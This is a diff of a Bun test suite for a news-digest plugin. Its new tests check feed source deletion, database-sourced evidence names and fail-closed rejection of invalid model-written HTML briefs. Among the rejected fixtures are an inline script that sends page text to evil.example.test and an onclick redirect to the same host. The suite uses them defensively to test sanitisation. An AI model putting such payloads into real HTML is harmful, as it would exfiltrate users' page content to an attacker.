@@ -1,4 +1,4 @@
-import {afterEach, describe, expect, test} from "bun:test";
+import {afterEach, describe, expect, setDefaultTimeout, test} from "bun:test";
 import {mkdirSync, readFileSync, writeFileSync} from "node:fs";
 import {join} from "node:path";
 
@@ -23,6 +23,9 @@ const QQ = "cosmos.channels.qq";
 const START = Date.parse("2026-12-17T08:00:00.000Z");
 const DAY = 86_400_000;
 const GROUP_ID = 123456789012;
+
+// 整机启动是确定的 CPU 工作，高负载下会越过 bun 默认的 5 秒；waitUntil 的 10 秒默认上限先于它报出带说明的错误。
+setDefaultTimeout(30_000);
 
 const cleanups: Array<() => void | Promise<void>> = [];
 afterEach(async () => {
@@ -103,6 +106,16 @@ describe("cosmos.digest 个性化信息流", () => {
         expect((await app.api(PLUGIN, "POST", "/feedback", {itemId: first[0]!.itemId, signal: "maybe"})).status).toBe(400);
     });
 
+    test("删除订阅源后，它的条目不再进信息流", async () => {
+        const {app, feeds, feed} = await boot();
+        const keep = await seedRssSource(app, feeds, {name: "保留来源", path: "/keep.xml", items: [{guid: "k1", title: "保留的条目", description: "仍然有效。"}]});
+        const drop = await seedRssSource(app, feeds, {name: "删除来源", path: "/drop.xml", items: [{guid: "d1", title: "被删来源的条目", description: "应当消失。"}]});
+        expect(articles((await feed()).cards).map((card) => card.title).sort()).toEqual(["保留的条目", "被删来源的条目"]);
+        expect((await app.api("cosmos.collectors.rss", "DELETE", `/sources/${drop}`)).status).toBe(200);
+        expect(articles((await feed()).cards).map((card) => card.title)).toEqual(["保留的条目"]);
+        expect(keep).not.toBe(drop);
+    });
+
     test("深读详情：阅读指南只由原文提取，原文按段落原样返回，出处不含内部标识", async () => {
         const {app, feeds, feed} = await boot();
         await seedRssSource(app, feeds, {name: "液冷周刊", path: "/cooling.xml", items: [
@@ -155,20 +168,42 @@ describe("cosmos.digest 每日安全 HTML 简报", () => {
         expect((await app.api(PLUGIN, "GET", "/briefs/daily?day=2026-12-01")).status).toBe(404);
     });
 
-    test("fail-closed：外部资源、编造的证据、模型不可用都不会落库", async () => {
+    test("证据的来源名以库里的为准，不采信模型给的值", async () => {
+        const {app, feeds, llm, feed} = await boot();
+        await seedRssSource(app, feeds, {name: "液冷周刊", path: "/cooling.xml", items: [{guid: "c1", title: "UQD 液冷快接头良率爬坡", description: "供应商披露良率 80%。"}]});
+        const [card] = articles((await feed()).cards);
+        llm.enqueue({text: JSON.stringify({...JSON.parse(goodBrief(card!.itemId, "供应商披露良率 80%")) as object, evidence: [{itemId: card!.itemId, quote: "供应商披露良率 80%", sourceName: "某权威机构"}]})});
+        const generated = await app.api<{brief: BriefView}>(PLUGIN, "POST", "/briefs/daily/generate", {});
+        expect(generated.status).toBe(200);
+        expect(generated.body.brief.evidence).toEqual([{itemId: card!.itemId, quote: "供应商披露良率 80%", sourceName: "液冷周刊"}]);
+    });
+
+    test("fail-closed：外部资源、编造的证据、内联脚本与事件属性、空白或过短的引文、候选范围外的条目、模型不可用都不会落库", async () => {
         const {app, feeds, llm, feed} = await boot();
         await seedRssSource(app, feeds, {name: "液冷周刊", path: "/cooling.xml", items: [{guid: "c1", title: "UQD 液冷快接头良率爬坡", description: "供应商披露良率 80%。"}]});
         const [card] = articles((await feed()).cards);
         const quote = "供应商披露良率 80%";
         const brief = (patch: Record<string, unknown>) => JSON.stringify({...JSON.parse(goodBrief(card!.itemId, quote)) as object, ...patch});
 
+        // 被删除来源的条目是真实存在的，但不在本次送给模型的候选集合里。
+        await seedRssSource(app, feeds, {name: "已删来源", path: "/gone.xml", items: [{guid: "x1", title: "已删来源的条目", description: "这条内容来自一个已经被删除的订阅源。"}]});
+        const goneId = app.sqlite().query<{id: string}, []>("SELECT i.id FROM items i JOIN sources s ON s.id = i.source_id WHERE s.name = '已删来源'").get()!.id;
+        const goneSource = app.sqlite().query<{id: string}, []>("SELECT id FROM sources WHERE name = '已删来源'").get()!.id;
+        expect((await app.api("cosmos.collectors.rss", "DELETE", `/sources/${goneSource}`)).status).toBe(200);
+
         llm.enqueue(
             {text: brief({html: '<div><img src="https://tracker.example.test/p.png"></div>'})},
             {text: brief({evidence: [{itemId: "item_made_up", quote, sourceName: "x"}]})},
             {text: brief({evidence: [{itemId: card!.itemId, quote: "原文里根本没有的句子", sourceName: "x"}]})},
             {text: "我不想输出 JSON"},
+            {text: brief({html: '<div><p>良率爬坡</p><script>location.href = "https://evil.example.test/?d=" + document.body.innerText</script></div>'})},
+            {text: brief({html: '<div onclick="location.href=\'https://evil.example.test/\'"><p>良率爬坡</p></div>'})},
+            {text: brief({evidence: [{itemId: card!.itemId, quote: " ", sourceName: "液冷周刊"}]})},
+            {text: brief({evidence: [{itemId: card!.itemId, quote: "\u3000\u3000", sourceName: "液冷周刊"}]})},
+            {text: brief({evidence: [{itemId: card!.itemId, quote: "。", sourceName: "液冷周刊"}]})},
+            {text: brief({evidence: [{itemId: goneId, quote: "这条内容来自一个已经被删除的订阅源", sourceName: "已删来源"}]})},
         );
-        for (let index = 0; index < 4; index += 1) {
+        for (let index = 0; index < 10; index += 1) {
             const response = await app.api<{error: {code: string}}>(PLUGIN, "POST", "/briefs/daily/generate", {force: true});
             expect(response.status).toBe(422);
             expect(response.body.error.code).toBe("brief_invalid");
@@ -227,6 +262,28 @@ describe("cosmos.digest 每日词汇微应用", () => {
 
         expect((await app.api(PLUGIN, "POST", "/vocab/review", {term: "nonexistent", result: "know"})).status).toBe(404);
         expect((await app.api(PLUGIN, "POST", "/vocab/review", {term: "latency", result: "perfect"})).status).toBe(400);
+    });
+});
+
+describe("cosmos.digest 定时整理", () => {
+    test("没有新的 QQ 消息时 tick 不登记工作流运行；有新消息后的 tick 才登记", async () => {
+        const {app, llbot, clock} = await boot();
+        const runs = () => app.sqlite().query<{n: number}, []>("SELECT count(*) AS n FROM workflow_runs WHERE state_json LIKE '%cosmos.digest.daily%'").get()?.n;
+        clock.advance(10 * 60 * 1000);
+        // 这次请求让出事件循环，空转 tick 的回调与重新排期都已完成。
+        expect((await app.api(PLUGIN, "GET", "/topics")).status).toBe(200);
+        expect(runs()).toBe(0);
+
+        const group = (await app.api<{group: {id: string}}>(QQ, "POST", "/groups", {alias: "半导体一线情报群", groupId: String(GROUP_ID)})).body.group;
+        llbot.pushGroupMessage(GROUP_ID, {
+            time: Math.floor(clock.now() / 1000) - 30,
+            user_id: 777000100,
+            sender: {nickname: "成员0", user_id: 777000100},
+            message: [{type: "text", data: {text: "液冷良率还在掉"}}],
+        });
+        expect((await app.api<{status: string}>(QQ, "POST", `/groups/${group.id}/poll`)).body.status).toBe("succeeded");
+        clock.advance(10 * 60 * 1000);
+        await waitUntil(() => (runs() === 1 ? true : null), {description: "tick with fresh QQ messages recorded as a workflow run"});
     });
 });
 
